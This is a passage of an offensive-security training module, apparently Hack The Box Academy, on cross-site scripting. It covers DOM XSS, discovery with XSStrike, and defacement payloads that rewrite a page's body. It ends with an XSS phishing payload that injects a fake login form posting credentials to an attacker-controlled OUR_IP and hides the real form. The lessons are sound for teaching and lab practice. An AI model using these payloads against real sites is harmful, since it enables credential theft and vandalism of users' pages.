+</code></pre></div><p>The above line creates a new HTML image object, which has a <code>onerror</code> attribute that can execute JavaScript code when the image is not found. So, as we provided an empty image link (<code>""</code>), our code should always get executed without having to use <code>&lt;script&gt;</code> tags:</p>
+<p><img class="md-image" src="../../assets/media/5e/5ebf486dc9074f3e.webp" alt="To-Do List with input 'or=alert(window.origin)>' and 'Add' button. Popup with IP 46.101.23.188:32648 and 'OK' button." width="866" height="259" loading="lazy" decoding="async" data-full="../../assets/media/5e/5ebf486dc9074f3e.webp" data-caption="To-Do List with input 'or=alert(window.origin)>' and 'Add' button. Popup with IP 46.101.23.188:32648 and 'OK' button."></p>
+<p>To target a user with this DOM XSS vulnerability, we can once again copy the URL from the browser and share it with them, and once they visit it, the JavaScript code should execute. Both of these payloads are among the most basic XSS payloads. There are many instances where we may need to use various payloads depending on the security of the web application and the browser, which we will discuss in the next section.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>XSS Discovery<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>By now, we should have a good understanding of what an XSS vulnerability is, the three types of XSS, and how each type differs from the others. We should also understand how XSS works through injecting JavaScript code into the client-side page source, thus executing additional code, which we will later learn how to utilize to our advantage.</p>
+<p>In this section, we will go through various ways of detecting XSS vulnerabilities within a web application. In web application vulnerabilities (and all vulnerabilities in general), detecting them can become as difficult as exploiting them. However, as XSS vulnerabilities are widespread, many tools can help us in detecting and identifying them.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Automated Discovery</h2>
+<p>Almost all Web Application Vulnerability Scanners (like <a href="https://www.tenable.com/products/nessus" target="_blank" rel="noopener noreferrer">Nessus</a>, <a href="https://portswigger.net/burp/pro" target="_blank" rel="noopener noreferrer">Burp Pro</a>, or <a href="https://www.zaproxy.org/" target="_blank" rel="noopener noreferrer">ZAP</a>) have various capabilities for detecting all three types of XSS vulnerabilities. These scanners usually do two types of scanning: A Passive Scan, which reviews client-side code for potential DOM-based vulnerabilities, and an Active Scan, which sends various types of payloads to attempt to trigger an XSS through payload injection in the page source.</p>
+<p>While paid tools usually have a higher level of accuracy in detecting XSS vulnerabilities (especially when security bypasses are required), we can still find open-source tools that can assist us in identifying potential XSS vulnerabilities. Such tools usually work by identifying input fields in web pages, sending various types of XSS payloads, and then comparing the rendered page source to see if the same payload can be found in it, which may indicate a successful XSS injection. Still, this will not always be accurate, as sometimes, even if the same payload was injected, it might not lead to a successful execution due to various reasons, so we must always manually verify the XSS injection.</p>
+<p>Some of the common open-source tools that can assist us in XSS discovery are <a href="https://github.com/s0md3v/XSStrike" target="_blank" rel="noopener noreferrer">XSS Strike</a>, <a href="https://github.com/rajeshmajumdar/BruteXSS" target="_blank" rel="noopener noreferrer">Brute XSS</a>, and <a href="https://github.com/epsylon/xsser" target="_blank" rel="noopener noreferrer">XSSer</a>. We can try <code>XSS Strike</code> by cloning it to our VM with <code>git clone</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/s0md3v/XSStrike.git
+cd XSStrike
+pip install -r requirements.txt
+python xsstrike.py
+
+XSStrike v3.1.4
+...SNIP...
+</code></pre></div><p>We can then run the script and provide it a URL with a parameter using <code>-u</code>. Let's try using it with our <code>Reflected XSS</code> example from the earlier section:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python xsstrike.py -u "http://SERVER_IP:PORT/index.php?task=test" 
+
+        XSStrike v3.1.4
+
+[~] Checking for DOM vulnerabilities 
+[+] WAF Status: Offline 
+[!] Testing parameter: task 
+[!] Reflections found: 1 
+[~] Analysing reflections 
+[~] Generating payloads 
+[!] Payloads generated: 3072 
+------------------------------------------------------------
+[+] Payload: &lt;HtMl%09onPoIntERENTER+=+confirm()&gt; 
+[!] Efficiency: 100 
+[!] Confidence: 10 
+[?] Would you like to continue scanning? [y/N]
+</code></pre></div><p>As we can see, the tool identified the parameter as vulnerable to XSS from the first payload. <code>Try to verify the above payload by testing it on one of the previous exercises. You may also try testing out the other tools and run them on the same exercises to see how capable they are in detecting XSS vulnerabilities.</code></p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Manual Discovery</h2>
+<p>When it comes to manual XSS discovery, the difficulty of finding the XSS vulnerability depends on the level of security of the web application. Basic XSS vulnerabilities can usually be found through testing various XSS payloads, but identifying advanced XSS vulnerabilities requires advanced code review skills.</p>
+<hr>
+<h4>XSS Payloads</h4>
+<p>The most basic method of looking for XSS vulnerabilities is manually testing various XSS payloads against an input field in a given web page. We can find huge lists of XSS payloads online, like the one on <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md" target="_blank" rel="noopener noreferrer">PayloadAllTheThings</a> or the one in <a href="https://github.com/payload-box/xss-payload-list" target="_blank" rel="noopener noreferrer">Payload-Box</a>. We can then begin testing these payloads one by one by copying each one and adding it in our form, and seeing whether an alert box pops up.</p>
+<div class="card bg-light">
+        <div class="card-body">
+                <p class="mb-0">Note: XSS can be injected into any input in the HTML page, which is not exclusive to HTML input fields, but may also be in HTTP headers like the Cookie or User-Agent (i.e., when their values are displayed on the page).</p>
+        </div>
+</div>
+<p>You will notice that the majority of the above payloads do not work with our example web applications, even though we are dealing with the most basic type of XSS vulnerabilities. This is because these payloads are written for a wide variety of injection points (like injecting after a single quote) or are designed to evade certain security measures (like sanitization filters). Furthermore, such payloads utilize a variety of injection vectors to execute JavaScript code, like basic <code>&lt;script&gt;</code> tags, other <code>HTML Attributes</code> like <code>&lt;img&gt;</code>, or even <code>CSS Style</code> attributes. This is why we can expect that many of these payloads will not work in all test cases, as they are designed to work with certain types of injections.</p>
+<p>This is why it is not very efficient to resort to manually copying/pasting XSS payloads, as even if a web application is vulnerable, it may take us a while to identify the vulnerability, especially if we have many input fields to test. This is why it may be more efficient to write our own Python script to automate sending these payloads and then comparing the page source to see how our payloads were rendered. This can help us in advanced cases where XSS tools cannot easily send and compare payloads. This way, we would have the advantage of customizing our tool to our target web application. However, this is an advanced approach to XSS discovery, and it is not part of the scope of this module.</p>
+<hr>
+<h2 id="section-5-h2-3" class="anchored">Code Review</h2>
+<p>The most reliable method of detecting XSS vulnerabilities is manual code review, which should cover both back-end and front-end code. If we understand precisely how our input is being handled all the way until it reaches the web browser, we can write a custom payload that should work with high confidence.</p>
+<p>In the previous section, we looked at a basic example of HTML code review when discussing the <code>Source</code> and <code>Sink</code> for DOM-based XSS vulnerabilities. This gave us a quick look at how front-end code review works in identifying XSS vulnerabilities, although on a very basic front-end example.</p>
+<p>We are unlikely to find any XSS vulnerabilities through payload lists or XSS tools for the more common web applications. This is because the developers of such web applications likely run their application through vulnerability assessment tools and then patch any identified vulnerabilities before release. For such cases, manual code review may reveal undetected XSS vulnerabilities, which may survive public releases of common web applications. These are also advanced techniques that are out of the scope of this module. Still, if you are interested in learning them, the <a href="https://academy.hackthebox.com/course/preview/secure-coding-101-javascript" target="_blank" rel="noopener noreferrer">Secure Coding 101: JavaScript</a> and the <a href="https://academy.hackthebox.com/course/preview/whitebox-pentesting-101-command-injection" target="_blank" rel="noopener noreferrer">Whitebox Pentesting 101: Command Injection</a> modules thoroughly cover this topic.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Defacing<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Now that we understand the different types of XSS and various methods of discovering XSS vulnerabilities in web pages, we can start learning how to exploit these XSS vulnerabilities. As previously mentioned, the damage and the scope of an XSS attack depends on the type of XSS, a stored XSS being the most critical, while a DOM-based being less so.</p>
+<p>One of the most common attacks usually used with stored XSS vulnerabilities is website defacing attacks. <code>Defacing</code> a website means changing its look for anyone who visits the website. It is very common for hacker groups to deface a website to claim that they had successfully hacked it, like when hackers defaced the UK National Health Service (NHS) <a href="https://www.bbc.co.uk/news/technology-43812539" target="_blank" rel="noopener noreferrer">back in 2018</a>. Such attacks can carry great media echo and may significantly affect a company's investments and share prices, especially for banks and technology firms.</p>
+<p>Although many other vulnerabilities may be utilized to achieve the same thing, stored XSS vulnerabilities are among the most used vulnerabilities for doing so.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">Defacement Elements</h2>
+<p>We can utilize injected JavaScript code (through XSS) to make a web page look any way we like. However, defacing a website is usually used to send a simple message (i.e., we successfully hacked you), so giving the defaced web page a beautiful look isn't really the primary target.</p>
+<p>Four HTML elements are usually utilized to change the main look of a web page:</p>
+<ul>
+<li>Background Color <code>document.body.style.background</code></li>
+<li>Background <code>document.body.background</code></li>
+<li>Page Title <code>document.title</code></li>
+<li>Page Text <code>DOM.innerHTML</code></li>
+</ul>
+<p>We can utilize two or three of these elements to write a basic message to the web page and even remove the vulnerable element, such that it would be more difficult to quickly reset the web page, as we will see next.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Changing Background</h2>
+<p>Let's go back to our <code>Stored XSS</code> exercise and use it as a basis for our attack. You can go back to the <code>Stored XSS</code> section to spawn the server and follow the next steps.</p>
+<p>To change a web page's background, we can choose a certain color or use an image. We will use a color as our background since most defacing attacks use a dark color for the background. To do so, we can use the following payload:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-property">body</span>.<span class="hljs-property">style</span>.<span class="hljs-property">background</span> = <span class="hljs-string">"#141d2b"</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: Here we set the background color to the default Hack The Box background color. We can use any other hex value, or can use a named color like <code> = "black"</code>.</p>
+    </div>
+</div>
+<p>Once we add our payload to the <code>To-Do</code> list, we will see that the background color changed:</p>
+<p><img class="md-image" src="../../assets/media/88/883fdaec1150ec39.webp" alt="To-Do List with 'Your Task' input and 'Reset' button." width="934" height="234" loading="lazy" decoding="async" data-full="../../assets/media/88/883fdaec1150ec39.webp" data-caption="To-Do List with 'Your Task' input and 'Reset' button."></p>
+<p>This will be persistent through page refreshes and will appear for anyone who visits the page, as we are utilizing a stored XSS vulnerability.</p>
+<p>Another option would be to set an image to the background using the following payload:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-property">body</span>.<span class="hljs-property">background</span> = <span class="hljs-string">"https://www.hackthebox.eu/images/logo-htb.svg"</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>Try using the above payload to see how the final result may look.</p>
+<hr>
+<h2 id="section-6-h2-3" class="anchored">Changing Page Title</h2>
+<p>We can change the page title from <code>2Do</code> to any title of our choosing, using the <code>document.title</code> JavaScript property:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-property">title</span> = <span class="hljs-string">'HackTheBox Academy'</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>We can see from the page window/tab that our new title has replaced the previous one:
+<img class="md-image" src="../../assets/media/4f/4f99c683b26243a2.webp" alt="Browser tab showing HackTheBox Academy." width="1248" height="82" loading="lazy" decoding="async" data-full="../../assets/media/4f/4f99c683b26243a2.webp" data-caption="Browser tab showing HackTheBox Academy."></p>
+<hr>
+<h2 id="section-6-h2-4" class="anchored">Changing Page Text</h2>
+<p>When we want to change the text displayed on the web page, we can utilize various JavaScript functions for doing so. For example, we can change the text of a specific HTML element/DOM using the <code>innerHTML</code> property:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"todo"</span>).<span class="hljs-property">innerHTML</span> = <span class="hljs-string">"New Text"</span>
+</code></pre></div><p>We can also utilize jQuery functions for more efficiently achieving the same thing or for changing the text of multiple elements in one line (to do so, the <code>jQuery</code> library must have been imported within the page source):</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">$(<span class="hljs-string">"#todo"</span>).<span class="hljs-title function_">html</span>(<span class="hljs-string">'New Text'</span>);
+</code></pre></div><p>This gives us various options to customize the text on the web page and make minor adjustments to meet our needs. However, as hacking groups usually leave a simple message on the web page and leave nothing else on it, we will change the entire HTML code of the main <code>body</code>, using <code>innerHTML</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementsByTagName</span>(<span class="hljs-string">'body'</span>)[<span class="hljs-number">0</span>].<span class="hljs-property">innerHTML</span> = <span class="hljs-string">"New Text"</span>
+</code></pre></div><p>As we can see, we can specify the <code>body</code> element with <code>document.getElementsByTagName('body')</code>, and by specifying <code>[0]</code>, we are selecting the first <code>body</code> element, which should change the entire text of the web page. We may also use <code>jQuery</code> to achieve the same thing. However, before sending our payload and making a permanent change, we should prepare our HTML code separately and then use <code>innerHTML</code> to set our HTML code to the page source.</p>
+<p>For our exercise, we will borrow the HTML code from the main page of <code>Hack The Box Academy</code>:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">center</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">h1</span> <span class="hljs-attr">style</span>=<span class="hljs-string">"color: white"</span>&gt;</span>Cyber Security Training<span class="hljs-tag">&lt;/<span class="hljs-name">h1</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">p</span> <span class="hljs-attr">style</span>=<span class="hljs-string">"color: white"</span>&gt;</span>by 
+        <span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">"https://academy.hackthebox.com/images/logo-htb.svg"</span> <span class="hljs-attr">height</span>=<span class="hljs-string">"25px"</span> <span class="hljs-attr">alt</span>=<span class="hljs-string">"HTB Academy"</span>&gt;</span>
+    <span class="hljs-tag">&lt;/<span class="hljs-name">p</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">center</span>&gt;</span>
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> It would be wise to try running our HTML code locally to see how it looks and to ensure that it runs as expected, before we commit to it in our final payload.</p>
+    </div>
+</div>
+<p>We will minify the HTML code into a single line and add it to our previous XSS payload. The final payload should be as follows:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementsByTagName</span>(<span class="hljs-string">'body'</span>)[<span class="hljs-number">0</span>].<span class="hljs-property">innerHTML</span> = <span class="hljs-string">'&lt;center&gt;&lt;h1 style="color: white"&gt;Cyber Security Training&lt;/h1&gt;&lt;p style="color: white"&gt;by &lt;img src="https://academy.hackthebox.com/images/logo-htb.svg" height="25px" alt="HTB Academy"&gt; &lt;/p&gt;&lt;/center&gt;'</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>Once we add our payload to the vulnerable <code>To-Do</code> list, we will see that our HTML code is now permanently part of the web page's source code and shows our message for anyone who visits the page:</p>
+<p><img class="md-image" src="../../assets/media/ab/ab103dda59e9e7c4.webp" alt="Cyber Security Training by Hack The Box." width="1058" height="230" loading="lazy" decoding="async" data-full="../../assets/media/ab/ab103dda59e9e7c4.webp" data-caption="Cyber Security Training by Hack The Box."></p>
+<p>By using three XSS payloads, we were able to successfully deface our target web page. If we look at the source code of the web page, we will see the original source code still exists, and our injected payloads appear at the end:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span> <span class="hljs-attr">class</span>=<span class="hljs-string">"list-unstyled"</span> <span class="hljs-attr">id</span>=<span class="hljs-string">"todo"</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-property">body</span>.<span class="hljs-property">style</span>.<span class="hljs-property">background</span> = <span class="hljs-string">"#141d2b"</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-property">title</span> = <span class="hljs-string">'HackTheBox Academy'</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementsByTagName</span>(<span class="hljs-string">'body'</span>)[<span class="hljs-number">0</span>].<span class="hljs-property">innerHTML</span> = <span class="hljs-string">'...SNIP...'</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span>
+</code></pre></div><p>This is because our injected JavaScript code changes the look of the page when it gets executed, which in this case, is at the end of the source code. If our injection was in an element in the middle of the source code, then other scripts or elements may get added after it, so we would have to account for them to get the final look we need.</p>
+<p>However, to ordinary users, the page looks defaced and shows our new look.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Phishing<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Another very common type of XSS attack is a phishing attack. Phishing attacks usually utilize legitimate-looking information to trick the victims into sending their sensitive information to the attacker. A common form of XSS phishing attacks is through injecting fake login forms that send the login details to the attacker's server, which may then be used to log in on behalf of the victim and gain control over their account and sensitive information.</p>
+<p>Furthermore, suppose we were to identify an XSS vulnerability in a web application for a particular organization. In that case, we can use such an attack as a phishing simulation exercise, which will also help us evaluate the security awareness of the organization's employees, especially if they trust the vulnerable web application and do not expect it to harm them.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">XSS Discovery</h2>
+<p>We start by attempting to find the XSS vulnerability in the web application at <code>/phishing</code> from the server at the end of this section. When we visit the website, we see that it is a simple online image viewer, where we can input a URL of an image, and it'll display it:</p>
+<p><img class="md-image" src="../../assets/media/dd/ddbd8bc8c1f7bec2.webp" alt="Online Image Viewer with Hack The Box logo." width="1437" height="389" loading="lazy" decoding="async" data-full="../../assets/media/dd/ddbd8bc8c1f7bec2.webp" data-caption="Online Image Viewer with Hack The Box logo."></p>
+<p>This form of image viewers is common in online forums and similar web applications. As we have control over the URL, we can start by using the basic XSS payload we've been using. But when we try that payload, we see that nothing gets executed, and we get the <code>dead image url</code> icon:</p>
+<p><img class="md-image" src="../../assets/media/4c/4cbfb82858e6b795.webp" alt="Online Image Viewer with Image URL input." width="1056" height="280" loading="lazy" decoding="async" data-full="../../assets/media/4c/4cbfb82858e6b795.webp" data-caption="Online Image Viewer with Image URL input."></p>
+<p>So, we must run the XSS Discovery process we previously learned to find a working XSS payload. <code>Before you continue, try to find an XSS payload that successfully executes JavaScript code on the page</code>.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: To understand which payload should work, try to view how your input is displayed in the HTML source after you add it.</p>
+    </div>
+</div>
+
+<hr>
+<h2 id="section-7-h2-2" class="anchored">Login Form Injection</h2>
+<p>Once we identify a working XSS payload, we can proceed to the phishing attack. To perform an XSS phishing attack, we must inject HTML code that displays a login form on the targeted page. This form should send the login information to a server we are listening on, such that once a user attempts to log in, we'd get their credentials.</p>
+<p>We can easily find HTML code for a basic login form, or we can write our own login form. The following example should present a login form:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">h3</span>&gt;</span>Please login to continue<span class="hljs-tag">&lt;/<span class="hljs-name">h3</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">action</span>=<span class="hljs-string">http://OUR_IP</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"username"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"username"</span> <span class="hljs-attr">placeholder</span>=<span class="hljs-string">"Username"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"password"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"password"</span> <span class="hljs-attr">placeholder</span>=<span class="hljs-string">"Password"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"submit"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"submit"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"Login"</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+</code></pre></div><p>In the above HTML code, <code>OUR_IP</code> is the IP of our VM, which we can find with the (<code>ip a</code>) command under <code>tun0</code>. We will later be listening on this IP to retrieve the credentials sent from the form. The login form should look as follows:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">div</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">h3</span>&gt;</span>Please login to continue<span class="hljs-tag">&lt;/<span class="hljs-name">h3</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"text"</span> <span class="hljs-attr">placeholder</span>=<span class="hljs-string">"Username"</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"text"</span> <span class="hljs-attr">placeholder</span>=<span class="hljs-string">"Password"</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"submit"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"Login"</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">br</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">br</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span>
+</code></pre></div><p>Next, we should prepare our XSS code and test it on the vulnerable form. To write HTML code to the vulnerable page, we can use the JavaScript function <code>document.write()</code>, and use it in the XSS payload we found earlier in the XSS Discovery step. Once we minify our HTML code into a single line and add it inside the <code>write</code> function, the final JavaScript code should be as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">write</span>(<span class="hljs-string">'&lt;h3&gt;Please login to continue&lt;/h3&gt;&lt;form action=http://OUR_IP&gt;&lt;input type="username" name="username" placeholder="Username"&gt;&lt;input type="password" name="password" placeholder="Password"&gt;&lt;input type="submit" name="submit" value="Login"&gt;&lt;/form&gt;'</span>);
+</code></pre></div><p>We can now inject this JavaScript code using our XSS payload (i.e., instead of running the <code>alert(window.origin)</code> JavaScript Code). In this case, we are exploiting a <code>Reflected XSS</code> vulnerability, so we can copy the URL and our XSS payload in its parameters, as we've done in the <code>Reflected XSS</code> section, and the page should look as follows when we visit the malicious URL:</p>
+<p><img class="md-image" src="../../assets/media/64/644c8fe15d3cd0fc.webp" alt="Online Image Viewer with Image URL input and login fields." width="1600" height="358" loading="lazy" decoding="async" data-full="../../assets/media/64/644c8fe15d3cd0fc.webp" data-caption="Online Image Viewer with Image URL input and login fields."></p>
+<hr>
+<h2 id="section-7-h2-3" class="anchored">Cleaning Up</h2>
+<p>We can see that the URL field is still displayed, which defeats our line of "<code>Please login to continue</code>". So, to encourage the victim to use the login form, we should remove the URL field, such that they may think that they have to log in to be able to use the page. To do so, we can use the JavaScript function <code>document.getElementById().remove()</code> function.</p>
+<p>To find the <code>id</code> of the HTML element we want to remove, we can open the <code>Page Inspector Picker</code> by clicking [<code>CTRL+SHIFT+C</code>] and then clicking on the element we need:
+<img class="md-image" src="../../assets/media/ee/ee36711ef0b3ac25.webp" alt="Page Inspector Picker" width="1600" height="460" loading="lazy" decoding="async" data-full="../../assets/media/ee/ee36711ef0b3ac25.webp" data-caption="Page Inspector Picker"></p>
+<p>As we see in both the source code and the hover text, the <code>url</code> form has the id <code>urlform</code>:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">role</span>=<span class="hljs-string">"form"</span> <span class="hljs-attr">action</span>=<span class="hljs-string">"index.php"</span> <span class="hljs-attr">method</span>=<span class="hljs-string">"GET"</span> <span class="hljs-attr">id</span>=<span class="hljs-string">'urlform'</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"text"</span> <span class="hljs-attr">placeholder</span>=<span class="hljs-string">"Image URL"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"url"</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+</code></pre></div><p>So, we can now use this id with the <code>remove()</code> function to remove the URL form:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">'urlform'</span>).<span class="hljs-title function_">remove</span>();
+</code></pre></div><p>Now, once we add this code to our previous JavaScript code (after the <code>document.write</code> function), we can use this new JavaScript code in our payload:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">write</span>(<span class="hljs-string">'&lt;h3&gt;Please login to continue&lt;/h3&gt;&lt;form action=http://OUR_IP&gt;&lt;input type="username" name="username" placeholder="Username"&gt;&lt;input type="password" name="password" placeholder="Password"&gt;&lt;input type="submit" name="submit" value="Login"&gt;&lt;/form&gt;'</span>);<span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">'urlform'</span>).<span class="hljs-title function_">remove</span>();
+</code></pre></div><p>When we try to inject our updated JavaScript code, we see that the URL form is indeed no longer displayed:</p>
+<p><img class="md-image" src="../../assets/media/43/43fde2960ddd4b75.webp" alt="Online Image Viewer with Image URL input and login fields for Username and Password." width="1600" height="426" loading="lazy" decoding="async" data-full="../../assets/media/43/43fde2960ddd4b75.webp" data-caption="Online Image Viewer with Image URL input and login fields for Username and Password."></p>
+<p>We also see that there's still a piece of the original HTML code left after our injected login form. This can be removed by simply commenting it out, by adding an HTML opening comment after our XSS payload:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html">...PAYLOAD... <span class="hljs-comment">&lt;!-- 
+</span></code></pre></div><p>As we can see, this removes the remaining bit of original HTML code, and our payload should be ready. The page now looks like it legitimately requires a login:</p>
+<p><img class="md-image" src="../../assets/media/5c/5c4ab7b1ba450173.webp" alt="Online Image Viewer with Username and Password login fields." width="1600" height="426" loading="lazy" decoding="async" data-full="../../assets/media/5c/5c4ab7b1ba450173.webp" data-caption="Online Image Viewer with Username and Password login fields."></p>
